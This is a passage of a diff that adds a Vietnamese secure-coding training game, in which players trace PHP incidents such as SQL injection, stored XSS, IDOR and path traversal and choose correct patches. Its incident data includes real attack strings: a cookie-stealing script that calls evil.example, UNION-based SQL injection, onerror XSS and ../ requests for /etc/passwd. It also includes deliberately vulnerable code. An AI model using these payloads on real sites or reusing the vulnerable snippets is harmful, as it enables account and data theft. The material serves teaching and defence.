@@ -1,0 +1,1131 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>On-Call ca trực đêm</title>
+<meta name="claude:search" content="Game 3D học bảo mật và sửa bug chạy trên trình duyệt. Người chơi điều khiển một kỹ sư trực đêm đi lại trong phòng server, tới các máy đang báo động, đọc log, tìm dòng code PHP lỗi, chọn bản vá rồi xem traffic phát lại để nhận XP. Có tám sự cố: SQL injection, XSS, IDOR, batch job bị crash, path traversal, CSRF, upload file độc hại và lưu mật khẩu bằng MD5. Thể loại: game giáo dục lập trình, secure coding, mô phỏng on-call.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Be+Vietnam+Pro:wght@400;500;600&family=Chakra+Petch:wght@500;600;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<style>
+/* Bố cục: cảnh 3D phủ toàn màn hình; HUD mỏng ở mép trên; bài toán mở trong một cửa sổ "console" ở giữa. */
+:root{
+  color-scheme: dark;
+  --night:#0b1420;      /* nền phòng server */
+  --panel:#111d2b;      /* nền cửa sổ */
+  --panel-2:#182839;    /* nền khối code */
+  --line:#2a4257;       /* viền */
+  --ink:#e6eef5;        /* chữ chính */
+  --muted:#8ea3b5;      /* chữ phụ */
+  --amber:#f2a541;      /* nhấn: nhân vật, hành động chính */
+  --cyan:#5cd6e0;       /* nhấn phụ: thông tin */
+  --bad:#ff5d5d;        /* cảnh báo */
+  --good:#56d68b;       /* đã xử lý */
+  --f-display:"Chakra Petch","Be Vietnam Pro",system-ui,sans-serif;
+  --f-body:"Be Vietnam Pro",system-ui,-apple-system,"Segoe UI",sans-serif;
+  --f-mono:"JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;
+}
+*{box-sizing:border-box}
+html,body{height:100%;margin:0}
+body{background:var(--night);color:var(--ink);font-family:var(--f-body);font-size:15px;line-height:1.5;overflow:hidden}
+#scene{position:fixed;inset:0;width:100%;height:100%;display:block;touch-action:none}
+button{font:inherit;color:inherit;cursor:pointer}
+button:focus-visible{outline:2px solid var(--cyan);outline-offset:2px}
+
+/* HUD */
+#hud{position:fixed;top:0;left:0;right:0;display:flex;flex-wrap:wrap;gap:10px;align-items:center;padding:12px 16px;pointer-events:none;
+  background:linear-gradient(#0b1420e6,#0b142000)}
+.brand{font-family:var(--f-display);font-weight:700;font-size:20px;letter-spacing:.04em;margin-right:auto}
+.brand small{display:block;font-family:var(--f-body);font-weight:400;font-size:12px;color:var(--muted);letter-spacing:0}
+.chip{background:#111d2bcc;border:1px solid var(--line);border-radius:8px;padding:6px 10px;font-size:13px;display:flex;gap:8px;align-items:center;font-variant-numeric:tabular-nums}
+.chip b{font-family:var(--f-display);font-weight:600;font-size:15px}
+.chip .lbl{color:var(--muted)}
+.bar{width:84px;height:6px;border-radius:3px;background:#22364a;overflow:hidden}
+.bar i{display:block;height:100%;background:var(--amber);width:0;transition:width .4s}
+#stab.low b{color:var(--bad)}
+
+#help{position:fixed;left:16px;bottom:14px;font-size:12.5px;color:var(--muted);pointer-events:none;max-width:60vw}
+#help kbd{font-family:var(--f-mono);font-size:11px;border:1px solid var(--line);border-radius:4px;padding:1px 5px;color:var(--ink);background:#111d2bcc}
+
+#prompt{position:fixed;left:50%;bottom:64px;transform:translateX(-50%);display:none}
+#prompt button{background:var(--amber);color:#1a1205;border:0;border-radius:10px;padding:10px 18px;font-family:var(--f-display);font-weight:600;font-size:16px;box-shadow:0 6px 24px #0008}
+#prompt kbd{font-family:var(--f-mono);background:#1a120533;border-radius:4px;padding:1px 6px;margin-right:6px}
+
+#toast{position:fixed;top:74px;left:50%;transform:translate(-50%,-20px);opacity:0;transition:.35s;pointer-events:none;
+  background:#2a1216f2;border:1px solid var(--bad);border-left-width:5px;border-radius:8px;padding:10px 16px;max-width:min(520px,calc(100vw - 32px))}
+#toast.on{opacity:1;transform:translate(-50%,0)}
+#toast.good{background:#10261bf2;border-color:var(--good)}
+#toast b{font-family:var(--f-display);display:block}
+#toast span{font-size:13px;color:var(--muted)}
+
+/* Lớp phủ mở đầu / kết thúc */
+.overlay{position:fixed;inset:0;display:none;align-items:center;justify-content:center;padding:16px;background:#0b1420b8;backdrop-filter:blur(3px)}
+.overlay.on{display:flex}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:28px;max-width:560px;width:100%;box-shadow:0 20px 60px #000a}
+.card h1{font-family:var(--f-display);font-size:34px;line-height:1.1;margin:0 0 4px;text-wrap:balance}
+.card h1 em{font-style:normal;color:var(--amber)}
+.card p{color:var(--muted);margin:10px 0}
+.card ol{margin:14px 0;padding-left:20px;display:grid;gap:6px}
+.card ol b{color:var(--ink)}
+.primary{background:var(--amber);color:#1a1205;border:0;border-radius:10px;padding:11px 20px;font-family:var(--f-display);font-weight:600;font-size:16px}
+.primary:disabled{opacity:.4;cursor:not-allowed}
+.ghost{background:transparent;border:1px solid var(--line);border-radius:10px;padding:10px 16px}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin:16px 0}
+.stats div{background:var(--panel-2);border-radius:10px;padding:12px;text-align:center}
+.stats b{display:block;font-family:var(--f-display);font-size:24px;color:var(--amber);font-variant-numeric:tabular-nums}
+.stats span{font-size:12px;color:var(--muted)}
+
+/* Cửa sổ sự cố */
+#modal{position:fixed;inset:0;display:none;align-items:center;justify-content:center;padding:16px;background:#0b142099}
+#modal.on{display:flex}
+.win{background:var(--panel);border:1px solid var(--line);border-radius:12px;width:min(820px,100%);max-height:100%;display:flex;flex-direction:column;box-shadow:0 24px 70px #000c;overflow:hidden}
+.win header{display:flex;gap:12px;align-items:center;padding:12px 16px;border-bottom:1px solid var(--line);background:#0e1926}
+.sev{font-family:var(--f-mono);font-size:11px;font-weight:600;background:var(--bad);color:#2a0707;border-radius:4px;padding:2px 7px}
+.win h2{font-family:var(--f-display);font-size:18px;margin:0;flex:1;min-width:0}
+.win h2 small{font-family:var(--f-mono);font-weight:400;font-size:12px;color:var(--muted);margin-left:8px}
+.x{background:transparent;border:1px solid var(--line);border-radius:8px;width:32px;height:32px;line-height:1}
+.steps{display:flex;gap:6px;padding:10px 16px;border-bottom:1px solid var(--line);overflow-x:auto}
+.steps span{font-size:12.5px;white-space:nowrap;padding:4px 10px;border-radius:999px;border:1px solid var(--line);color:var(--muted)}
+.steps span.cur{border-color:var(--amber);color:var(--amber)}
+.steps span.done{border-color:var(--good);color:var(--good)}
+.body{padding:16px;overflow-y:auto;display:grid;gap:12px}
+.brief{color:var(--muted);margin:0;max-width:68ch}
+.ask{font-weight:600;margin:0}
+.code{background:var(--panel-2);border:1px solid var(--line);border-radius:8px;overflow-x:auto;padding:6px 0}
+.ln{display:flex;width:max-content;min-width:100%;background:transparent;border:0;border-left:3px solid transparent;padding:2px 12px 2px 0;text-align:left;font-family:var(--f-mono);font-size:13px;line-height:1.6}
+.ln .no{width:38px;flex:none;text-align:right;padding-right:12px;color:#536a7e;user-select:none}
+.ln code{font-family:inherit;white-space:pre}
+.ln,.rq code{font-variant-ligatures:none}
+button.ln:hover:not(:disabled){background:#22364a}
+.ln:disabled{cursor:default;color:inherit}
+.ln.hit{background:#143424;border-left-color:var(--good)}
+.ln.miss{background:#3a181c;border-left-color:var(--bad)}
+.code i{font-style:normal}.code .s{color:#e8c47a}.code .v{color:var(--cyan)}.code .k{color:#c49bff}
+.fb{border-radius:8px;padding:10px 12px;font-size:14px;border:1px solid var(--line)}
+.fb.ok{border-color:var(--good);background:#10261b}
+.fb.no{border-color:var(--bad);background:#2a1216}
+.row{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+.patches{display:grid;gap:10px}
+.patch{background:transparent;border:1px solid var(--line);border-radius:10px;padding:10px;text-align:left;display:grid;gap:8px}
+.patch:hover{border-color:var(--muted)}
+.patch.sel{border-color:var(--amber);box-shadow:0 0 0 1px var(--amber) inset}
+.patch b{font-family:var(--f-display)}
+.patch .code{pointer-events:none}
+.patch .ln{padding-left:12px}
+.replay{display:grid;gap:6px}
+.rq{display:grid;grid-template-columns:92px 1fr;gap:4px 10px;align-items:start;background:var(--panel-2);border-radius:8px;padding:8px 10px;opacity:0;transform:translateY(6px);transition:.3s}
+.rq.on{opacity:1;transform:none}
+.tag{font-family:var(--f-mono);font-size:10.5px;font-weight:600;border-radius:4px;padding:2px 6px;text-align:center;border:1px solid}
+.tag.attack{color:var(--bad);border-color:var(--bad)}.tag.legit{color:var(--cyan);border-color:var(--cyan)}.tag.bad,.tag.check{color:var(--amber);border-color:var(--amber)}
+.rq code{font-family:var(--f-mono);font-size:12.5px;overflow-wrap:anywhere}
+.rq .out{grid-column:2;font-size:13px}
+.rq .out.ok{color:var(--good)}.rq .out.ng{color:var(--bad)}
+.result{display:none;gap:12px}.result.on{display:grid}
+.lesson{background:var(--panel-2);border-left:3px solid var(--cyan);border-radius:8px;padding:12px 14px}
+.lesson h3{font-family:var(--f-display);margin:0 0 6px;font-size:16px}
+.lesson ul{margin:0;padding-left:18px;display:grid;gap:4px;font-size:14px}
+.reward{font-family:var(--f-display);font-size:18px;color:var(--amber)}
+@media (max-width:520px){.card{padding:20px}.card h1{font-size:28px}#help{display:none}.rq{grid-template-columns:1fr}.rq .out{grid-column:1}}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+</head>
+<body>
+<canvas id="scene"></canvas>
+
+<div id="hud">
+  <div class="brand">ON-CALL<small>Ca trực đêm · phòng server tầng 3</small></div>
+  <div class="chip"><span class="lbl">Cấp</span><b id="lv">1</b><div class="bar"><i id="xpbar"></i></div><span id="xp">0 XP</span></div>
+  <div class="chip"><span class="lbl">Credit</span><b id="coin">0</b></div>
+  <div class="chip" id="stab"><span class="lbl">Ổn định</span><b id="stabv">100%</b></div>
+  <div class="chip"><span class="lbl">Ticket</span><b id="tk">0/8</b></div>
+</div>
+
+<div id="toast" role="status"><b></b><span></span></div>
+<div id="prompt"><button id="promptBtn" type="button"></button></div>
+<div id="help"><kbd>W</kbd><kbd>A</kbd><kbd>S</kbd><kbd>D</kbd> hoặc bấm vào sàn để di chuyển · <kbd>E</kbd> kiểm tra máy đang báo động · <kbd>Esc</kbd> đóng cửa sổ</div>
+
+<div id="modal" role="dialog" aria-modal="true" aria-labelledby="mTitle"></div>
+
+<div class="overlay on" id="intro">
+  <div class="card">
+    <h1>ON-CALL <em>ca trực đêm</em></h1>
+    <p>02:00 sáng. Bạn là kỹ sư trực duy nhất trong phòng server. Khi một máy nháy đỏ, hãy tới kiểm tra và xử lý trước khi sự cố lan rộng.</p>
+    <ol>
+      <li><b>Điều tra</b>: đọc log, chỉ ra dòng bất thường.</li>
+      <li><b>Tìm lỗi</b>: chỉ ra dòng code PHP gây ra sự cố.</li>
+      <li><b>Vá</b>: chọn bản vá. Có bản trông ổn nhưng vá hụt hoặc làm hỏng chức năng.</li>
+      <li><b>Theo dõi</b>: xem traffic phát lại. Tấn công phải bị chặn, request hợp lệ phải vẫn chạy.</li>
+    </ol>
+    <p>Trả lời sai làm giảm độ ổn định hệ thống. Xử lý xong nhận XP và credit.</p>
+    <button class="primary" id="startBtn" type="button">Bắt đầu ca trực</button>
+  </div>
+</div>
+
+<div class="overlay" id="outro">
+  <div class="card">
+    <h1>Hết ca. <em id="rank"></em></h1>
+    <p id="outroMsg"></p>
+    <div class="stats">
+      <div><b id="oXp">0</b><span>XP</span></div>
+      <div><b id="oCoin">0</b><span>Credit</span></div>
+      <div><b id="oStab">0%</b><span>Độ ổn định</span></div>
+    </div>
+    <button class="primary" id="againBtn" type="button">Trực lại từ đầu</button>
+  </div>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
+<script>
+'use strict';
+/* ============================================================
+   1. DỮ LIỆU SỰ CỐ
+   Mỗi sự cố: log (chọn dòng bất thường) -> code (chọn dòng lỗi)
+   -> patches (chọn bản vá) -> replay (kết quả theo từng bản vá).
+   ============================================================ */
+const INCIDENTS = [
+{
+  id:'sqli', host:'web-01', sev:'SEV-1', title:'Truy vấn bài viết chậm bất thường',
+  brief:'Trang /articles.php vừa trả về hơn 18 nghìn dòng trong một request và DB đang quá tải. Access log của web-01:',
+  logAsk:'Bấm vào dòng log cho thấy dấu hiệu tấn công.',
+  logs:[
+    '10:02:11 GET /articles.php?id=42                         200   12ms rows=1',
+    '10:02:13 GET /articles.php?id=17                         200   11ms rows=1',
+    '10:02:14 GET /articles.php?id=42%20OR%201=1              200  840ms rows=18234',
+    '10:02:15 GET /articles.php?id=42%20UNION%20SELECT%20email,password%20FROM%20users--  200  95ms rows=5120',
+    '10:02:16 GET /articles.php?id=8                          200   10ms rows=1'],
+  logAnswer:[2,3],
+  logOk:'Đúng. Tham số id chứa cú pháp SQL (OR 1=1, UNION SELECT). Đây là SQL injection.',
+  codeAsk:'Bấm vào dòng code tạo ra lỗ hổng.',
+  code:`<?php
+$id = $_GET['id'];
+$sql = "SELECT title, body FROM articles WHERE id = " . $id;
+$rows = $pdo->query($sql)->fetchAll();
+render($rows);`,
+  codeAnswer:[3],
+  near:{2:'Đọc input chưa phải là lỗi. Lỗi nằm ở cách input được đưa vào câu SQL.',4:'Dòng này chỉ chạy chuỗi SQL đã bị ghép sẵn. Hãy tìm nơi chuỗi đó được tạo ra.'},
+  codeOk:'Đúng. Input của người dùng được nối thẳng vào chuỗi SQL nên kẻ tấn công thay đổi được cấu trúc câu truy vấn.',
+  patches:[
+    {name:'Escape bằng addslashes()',
+     code:`$id = addslashes($_GET['id']);
+$sql = "SELECT title, body FROM articles WHERE id = " . $id;`,
+     out:[['200, 1 dòng',1],['200, trả về 18.234 dòng',0],['200, lộ email và password của users',0],['200, 1 dòng',1]],
+     verdict:'addslashes() chỉ thêm dấu \\ trước dấu nháy. Ở đây id nằm trong ngữ cảnh số, không có nháy bao quanh, nên payload "42 OR 1=1" đi qua nguyên vẹn.'},
+    {name:'Validate kiểu số và dùng prepared statement', good:true,
+     code:`$id = filter_input(INPUT_GET, 'id', FILTER_VALIDATE_INT);
+if ($id === false || $id === null) {
+    http_response_code(400);
+    exit;
+}
+$stmt = $pdo->prepare('SELECT title, body FROM articles WHERE id = :id');
+$stmt->execute([':id' => $id]);
+$rows = $stmt->fetchAll();`,
+     out:[['200, 1 dòng',1],['400 Bad Request',1],['400 Bad Request',1],['200, 1 dòng',1]],
+     verdict:'Dữ liệu và câu lệnh SQL được tách riêng, input không còn thay đổi được cấu trúc truy vấn.'},
+    {name:'Chặn từ khoá UNION',
+     code:`$id = $_GET['id'];
+if (stripos($id, 'union') !== false) {
+    die('blocked');
+}
+$sql = "SELECT title, body FROM articles WHERE id = " . $id;`,
+     out:[['200, 1 dòng',1],['200, trả về 18.234 dòng',0],['bị chặn',1],['200, 1 dòng',1]],
+     verdict:'Blacklist chỉ chặn được payload đã biết. "OR 1=1" không chứa từ UNION nên vẫn lọt.'}],
+  replay:[['legit','GET /articles.php?id=42'],['attack','GET /articles.php?id=42 OR 1=1'],['attack','GET /articles.php?id=42 UNION SELECT email,password FROM users--'],['legit','GET /articles.php?id=8']],
+  lesson:{title:'SQL injection',points:[
+    'Nguyên nhân: nối input vào chuỗi SQL, khiến dữ liệu được hiểu như mã lệnh.',
+    'Cách sửa chuẩn: prepared statement với tham số ràng buộc.',
+    'Validate kiểu dữ liệu ở biên (FILTER_VALIDATE_INT) để trả 400 sớm.',
+    'addslashes() và blacklist từ khoá không phải là biện pháp phòng thủ.']}
+},
+{
+  id:'xss', host:'web-02', sev:'SEV-2', title:'Người dùng bị đăng xuất hàng loạt',
+  brief:'Nhiều người dùng báo mất phiên đăng nhập sau khi mở trang bài viết có bình luận. Log của web-02:',
+  logAsk:'Bấm vào dòng log cho thấy dấu hiệu tấn công.',
+  logs:[
+    '11:40:02 POST /comment.php  body="Bài viết hay quá!"                              302',
+    '11:40:09 POST /comment.php  body="<script>fetch(\'//evil.example/?c=\'+document.cookie)<\/script>"  302',
+    '11:40:15 GET  /post.php?id=77                                                     200',
+    '11:40:31 POST /comment.php  body="Điều kiện x<y và y>z có đúng không?"            302',
+    '11:41:03 GET  /post.php?id=77                                                     200'],
+  logAnswer:[1],
+  logOk:'Đúng. Bình luận chứa thẻ script gửi cookie sang máy chủ khác. Đây là stored XSS: mã độc được lưu lại và chạy với mọi người xem trang.',
+  codeAsk:'Bấm vào dòng trong template đã in mã độc ra trang.',
+  code:`<?php foreach ($comments as $c): ?>
+  <div class="comment">
+    <b><?= htmlspecialchars($c['author'], ENT_QUOTES, 'UTF-8') ?></b>
+    <p><?= $c['body'] ?></p>
+  </div>
+<?php endforeach; ?>`,
+  codeAnswer:[4],
+  near:{3:'Dòng này đã escape đúng cách. Hãy so sánh nó với dòng bên dưới.'},
+  codeOk:'Đúng. Nội dung bình luận được in thẳng ra HTML mà không escape, nên trình duyệt chạy nó như mã của trang.',
+  patches:[
+    {name:'Xoá thẻ bằng strip_tags()',
+     code:`<p><?= strip_tags($c['body']) ?></p>`,
+     out:[['Thẻ script bị xoá',1],['Thẻ img bị xoá',1],['Hiển thị "Điều kiện xz có đúng không?", mất nội dung',0],['Hiển thị đúng',1]],
+     verdict:'Chặn được tấn công nhưng gây regression: strip_tags() coi "<y và y>" là một thẻ và xoá mất, làm sai nội dung bình luận hợp lệ.'},
+    {name:'Escape khi xuất bằng htmlspecialchars()', good:true,
+     code:`<p><?= htmlspecialchars($c['body'], ENT_QUOTES, 'UTF-8') ?></p>`,
+     out:[['Hiển thị dạng văn bản, không chạy',1],['Hiển thị dạng văn bản, không chạy',1],['Hiển thị đúng "x<y và y>z"',1],['Hiển thị đúng',1]],
+     verdict:'Mọi ký tự đặc biệt được chuyển thành thực thể HTML. Trình duyệt hiển thị chúng như văn bản, nội dung hợp lệ giữ nguyên.'},
+    {name:'Xoá chuỗi <script>',
+     code:`<p><?= str_replace('<script>', '', $c['body']) ?></p>`,
+     out:[['Thẻ mở bị xoá, script không chạy',1],['onerror vẫn chạy JavaScript',0],['Trình duyệt coi "<y và y>" là thẻ, mất nội dung',0],['Hiển thị đúng',1]],
+     verdict:'XSS không cần thẻ script. Thuộc tính sự kiện như onerror vẫn chạy được mã, nên blacklist này vá hụt.'}],
+  replay:[['attack','<script>fetch(\'//evil.example/?c=\'+document.cookie)<\/script>'],['attack','<img src=x onerror=alert(1)>'],['legit','Điều kiện x<y và y>z có đúng không?'],['legit','Bài viết hay quá!']],
+  lesson:{title:'Cross-site scripting (stored XSS)',points:[
+    'Nguyên nhân: dữ liệu của người dùng được in ra HTML mà không escape.',
+    'Escape tại thời điểm xuất, theo đúng ngữ cảnh. Với nội dung HTML: htmlspecialchars($s, ENT_QUOTES, \'UTF-8\').',
+    'Lọc hoặc xoá thẻ dễ bị vượt qua và dễ làm hỏng dữ liệu hợp lệ.',
+    'Lớp phòng thủ bổ sung: cookie HttpOnly và Content-Security-Policy.']}
+},
+{
+  id:'idor', host:'api-01', sev:'SEV-1', title:'Hoá đơn của khách bị người khác tải về',
+  brief:'Một khách hàng báo hoá đơn của họ xuất hiện trên diễn đàn. Log của api-01:',
+  logAsk:'Bấm vào một dòng log cho thấy hành vi bất thường.',
+  logs:[
+    '14:20:01 user=2001 GET /api/invoice.php?id=5002  200',
+    '14:21:10 user=1337 GET /api/invoice.php?id=5001  200',
+    '14:21:11 user=1337 GET /api/invoice.php?id=5002  200',
+    '14:21:11 user=1337 GET /api/invoice.php?id=5003  200',
+    '14:21:12 user=1337 GET /api/invoice.php?id=5004  200'],
+  logAnswer:[2,3,4],
+  logOk:'Đúng. user 1337 dò tuần tự các id hoá đơn và đều nhận 200, kể cả hoá đơn 5002 của user 2001.',
+  codeAsk:'Bấm vào dòng code cho phép đọc hoá đơn của người khác.',
+  code:`<?php
+session_start();
+$userId = $_SESSION['user_id'] ?? null;
+if ($userId === null) { http_response_code(401); exit; }
+$invoiceId = (int)($_GET['id'] ?? 0);
+$stmt = $pdo->prepare('SELECT * FROM invoices WHERE id = :id');
+$stmt->execute([':id' => $invoiceId]);
+echo json_encode($stmt->fetch());`,
+  codeAnswer:[6],
+  near:{4:'Dòng này kiểm tra đã đăng nhập hay chưa (authentication) và nó làm đúng. Thứ còn thiếu là kiểm tra quyền sở hữu.',5:'Ép kiểu int ở đây là đúng. Vấn đề là hoá đơn đó thuộc về ai.',7:'Dòng này chỉ thực thi câu truy vấn. Hãy xem điều kiện WHERE của nó.'},
+  codeOk:'Đúng. Câu truy vấn chỉ lọc theo id hoá đơn, không kiểm tra hoá đơn có thuộc về người đang đăng nhập hay không.',
+  patches:[
+    {name:'Ràng buộc quyền sở hữu trong truy vấn', good:true,
+     code:`$stmt = $pdo->prepare(
+    'SELECT * FROM invoices WHERE id = :id AND user_id = :uid'
+);
+$stmt->execute([':id' => $invoiceId, ':uid' => $userId]);
+$invoice = $stmt->fetch();
+if ($invoice === false) {
+    http_response_code(404);
+    exit;
+}
+echo json_encode($invoice);`,
+     out:[['200, hoá đơn của chính mình',1],['404 Not Found',1],['404 Not Found',1],['200, hoá đơn của chính mình',1]],
+     verdict:'Quyền truy cập được kiểm tra ở server, dựa trên user_id lấy từ session. Trả 404 để không tiết lộ id nào đang tồn tại.'},
+    {name:'Mã hoá id bằng base64 cho khó đoán',
+     code:`$invoiceId = (int)base64_decode($_GET['id'] ?? '');
+$stmt = $pdo->prepare('SELECT * FROM invoices WHERE id = :id');`,
+     out:[['200',1],['200, lộ hoá đơn của user 2001',0],['200, lộ hoá đơn của người khác',0],['200',1]],
+     verdict:'base64 là mã hoá hiển thị, ai cũng tự tạo được. Che giấu id không thay thế được kiểm tra quyền.'},
+    {name:'So sánh user_id trên URL với session',
+     code:`if (($_GET['user_id'] ?? '') != $userId) {
+    http_response_code(403);
+    exit;
+}`,
+     out:[['403, client hiện tại không gửi user_id',0],['200, kẻ tấn công gửi user_id=1337 của chính họ',0],['200, lộ hoá đơn của người khác',0],['403, client hiện tại không gửi user_id',0]],
+     verdict:'Tham số do client gửi lên không chứng minh được quyền sở hữu hoá đơn. Bản vá này vừa không chặn được tấn công vừa làm hỏng client đang chạy.'}],
+  replay:[['legit','user=2001 GET /api/invoice.php?id=5002 (hoá đơn của 2001)'],['attack','user=1337 GET /api/invoice.php?id=5002 (hoá đơn của 2001)'],['attack','user=1337 GET /api/invoice.php?id=5003'],['legit','user=1337 GET /api/invoice.php?id=5001 (hoá đơn của 1337)']],
+  lesson:{title:'IDOR (Insecure Direct Object Reference)',points:[
+    'Đăng nhập rồi (authentication) chưa có nghĩa là được phép (authorization).',
+    'Mỗi truy vấn theo id phải kèm điều kiện sở hữu, lấy từ session ở server.',
+    'Không tin tham số do client gửi để quyết định quyền.',
+    'id khó đoán (UUID) chỉ là lớp phụ, không phải biện pháp kiểm soát truy cập.']}
+},
+{
+  id:'batch', host:'batch-01', sev:'SEV-3', title:'Batch import đêm dừng giữa chừng',
+  brief:'Job import.php chạy lúc 02:00 chỉ nhập được 1 trên 3 dòng rồi dừng. Log của batch-01:',
+  logAsk:'Bấm vào dòng log là nguyên nhân gốc (không phải triệu chứng).',
+  logs:[
+    '02:00:01 cron: start import.php (3 rows)',
+    '02:00:01 import: row 0 saved',
+    '02:00:01 PHP Notice:  Undefined index: enterprise in /app/batch/import.php on line 4',
+    '02:00:01 PHP Fatal error:  Uncaught Error: Call to a member function getPrice() on null in /app/batch/import.php:5',
+    '02:00:01 cron: import.php exited with code 255'],
+  logAnswer:[2],
+  logHint:{3:'Fatal error là triệu chứng. Hãy xem dòng ngay trước nó: vì sao biến lại là null?',4:'Exit code 255 là hậu quả cuối cùng. Nguyên nhân nằm ở phía trên.'},
+  logOk:'Đúng. Ở PHP 7.4, đọc một key không tồn tại chỉ sinh Notice và trả về null. Null đó gây ra Fatal error ở dòng kế tiếp.',
+  codeAsk:'Bấm vào dòng code cần sửa.',
+  code:`<?php
+foreach ($rows as $i => $row) {
+    $email = trim($row['email']);
+    $plan  = $plans[$row['plan']];
+    $price = $plan->getPrice();
+    save($email, $price);
+}
+exit(0);`,
+  codeAnswer:[4],
+  near:{5:'Dòng này là nơi chương trình chết, nhưng giá trị null đến từ dòng phía trên.',8:'exit(0) cũng cần xem lại, nhưng trước hết hãy tìm nơi sinh ra giá trị null.'},
+  codeOk:'Đúng. Giá trị plan trong dữ liệu đầu vào không được kiểm tra trước khi dùng làm key của mảng.',
+  patches:[
+    {name:'Tắt cảnh báo bằng toán tử @',
+     code:`$plan  = @$plans[$row['plan']];
+$price = $plan->getPrice();`,
+     out:[['Đã lưu',1],['Fatal error: getPrice() on null',0],['Không chạy tới',0],['Exit 255, log mất luôn dòng Notice',0]],
+     verdict:'@ chỉ ẩn Notice, $plan vẫn là null và job vẫn chết. Giờ còn khó chẩn đoán hơn vì mất dấu vết trong log.'},
+    {name:'Validate, ghi log, bỏ qua dòng lỗi và trả exit code đúng', good:true,
+     code:`$planKey = $row['plan'] ?? '';
+if (!isset($plans[$planKey])) {
+    error_log("import: row {$i} unknown plan '{$planKey}', skipped");
+    $failed++;
+    continue;
+}
+$plan = $plans[$planKey];
+// ... cuối file:
+exit($failed > 0 ? 1 : 0);`,
+     out:[['Đã lưu',1],['Bỏ qua, log ghi rõ số dòng và giá trị plan',1],['Đã lưu',1],['Exit 1, cron báo có dòng lỗi cần xem',1]],
+     verdict:'Dòng dữ liệu xấu được ghi log đủ để chẩn đoán, các dòng còn lại vẫn được nhập, và exit code phản ánh đúng kết quả.'},
+    {name:'Bọc cả vòng lặp trong try/catch rỗng',
+     code:`try {
+    foreach ($rows as $i => $row) { /* ... */ }
+} catch (Throwable $e) {
+}
+exit(0);`,
+     out:[['Đã lưu',1],['Lỗi bị nuốt, không có log',0],['Không được nhập vì vòng lặp đã thoát',0],['Exit 0, cron báo thành công giả',0]],
+     verdict:'Job không còn crash nhưng dữ liệu vẫn thiếu, và hệ thống giám sát báo thành công. Lỗi im lặng là loại khó phát hiện nhất.'}],
+  replay:[['legit','Dòng 0: plan=basic'],['bad','Dòng 1: plan=enterprise (không có trong $plans)'],['legit','Dòng 2: plan=pro'],['check','Exit code trả về cho cron']],
+  lesson:{title:'Undefined index và exit code của batch',points:[
+    'PHP 7.4: key không tồn tại chỉ sinh Notice và trả null, lỗi thật nổ ra ở chỗ khác.',
+    'Kiểm tra bằng isset() hoặc ?? trước khi dùng dữ liệu bên ngoài làm key.',
+    'Log phải đủ để chẩn đoán: dòng nào, giá trị gì.',
+    'Batch phải trả exit code khác 0 khi có lỗi. Không dùng @ hay catch rỗng để che lỗi.']}
+},
+{
+  id:'traversal', host:'file-01', sev:'SEV-1', title:'File cấu hình bị tải ra ngoài',
+  brief:'Hệ thống giám sát báo có request tải file nằm ngoài thư mục uploads. Log của file-01:',
+  logAsk:'Bấm vào dòng log cho thấy dấu hiệu tấn công.',
+  logs:[
+    '09:15:02 GET /download.php?file=report-2026-11.pdf          200  48211 bytes',
+    '09:15:40 GET /download.php?file=../../../../etc/passwd      200   2310 bytes',
+    '09:15:44 GET /download.php?file=../config/database.php      200    612 bytes',
+    '09:16:10 GET /download.php?file=invoice-881.pdf             200  30544 bytes'],
+  logAnswer:[1,2],
+  logOk:'Đúng. Chuỗi ../ trong tham số file đưa đường dẫn ra khỏi thư mục uploads. Đây là path traversal.',
+  codeAsk:'Bấm vào dòng code tạo ra lỗ hổng.',
+  code:`<?php
+$file = $_GET['file'] ?? '';
+$path = '/var/app/uploads/' . $file;
+if (!is_file($path)) { http_response_code(404); exit; }
+header('Content-Type: application/octet-stream');
+readfile($path);`,
+  codeAnswer:[3],
+  near:{2:'Đọc input chưa phải là lỗi. Hãy xem input đó được ghép vào đâu.',4:'is_file() chỉ kiểm tra file có tồn tại. /etc/passwd cũng tồn tại.',6:'readfile() chỉ đọc đường dẫn đã được ghép sẵn ở phía trên.'},
+  codeOk:'Đúng. Tên file từ người dùng được nối thẳng vào đường dẫn, không kiểm tra kết quả cuối cùng có còn nằm trong thư mục uploads hay không.',
+  patches:[
+    {name:'Xoá chuỗi ../ khỏi tên file',
+     code:`$file = str_replace('../', '', $_GET['file'] ?? '');
+$path = '/var/app/uploads/' . $file;`,
+     out:[['200, tải được file',1],['404 Not Found',1],['200, lộ /etc/passwd',0],['404 Not Found',1],['200, tải được file',1]],
+     verdict:'str_replace() chỉ chạy một lượt. Chuỗi "....//" sau khi bị xoá "../" ở giữa lại thành "../", nên payload vẫn đi qua.'},
+    {name:'Chuẩn hoá bằng realpath() rồi kiểm tra thư mục gốc', good:true,
+     code:`$base = realpath('/var/app/uploads');
+$path = realpath($base . '/' . ($_GET['file'] ?? ''));
+if ($path === false
+    || strpos($path, $base . DIRECTORY_SEPARATOR) !== 0
+    || !is_file($path)) {
+    http_response_code(404);
+    exit;
+}`,
+     out:[['200, tải được file',1],['404 Not Found',1],['404 Not Found',1],['404 Not Found',1],['200, tải được file',1]],
+     verdict:'realpath() giải hết mọi ../ thành đường dẫn tuyệt đối. Kiểm tra tiền tố trên kết quả đó thì không còn cách viết nào thoát ra ngoài thư mục uploads.'},
+    {name:'Chỉ cho phép đuôi .pdf',
+     code:`$file = $_GET['file'] ?? '';
+if (substr($file, -4) !== '.pdf') {
+    http_response_code(403);
+    exit;
+}
+$path = '/var/app/uploads/' . $file;`,
+     out:[['200, tải được file',1],['403 Forbidden',1],['403 Forbidden',1],['200, lộ bảng lương trong thư mục private',0],['200, tải được file',1]],
+     verdict:'Kiểm tra đuôi file không ngăn được việc đi ra thư mục khác. Mọi file .pdf trên máy chủ vẫn tải được.'}],
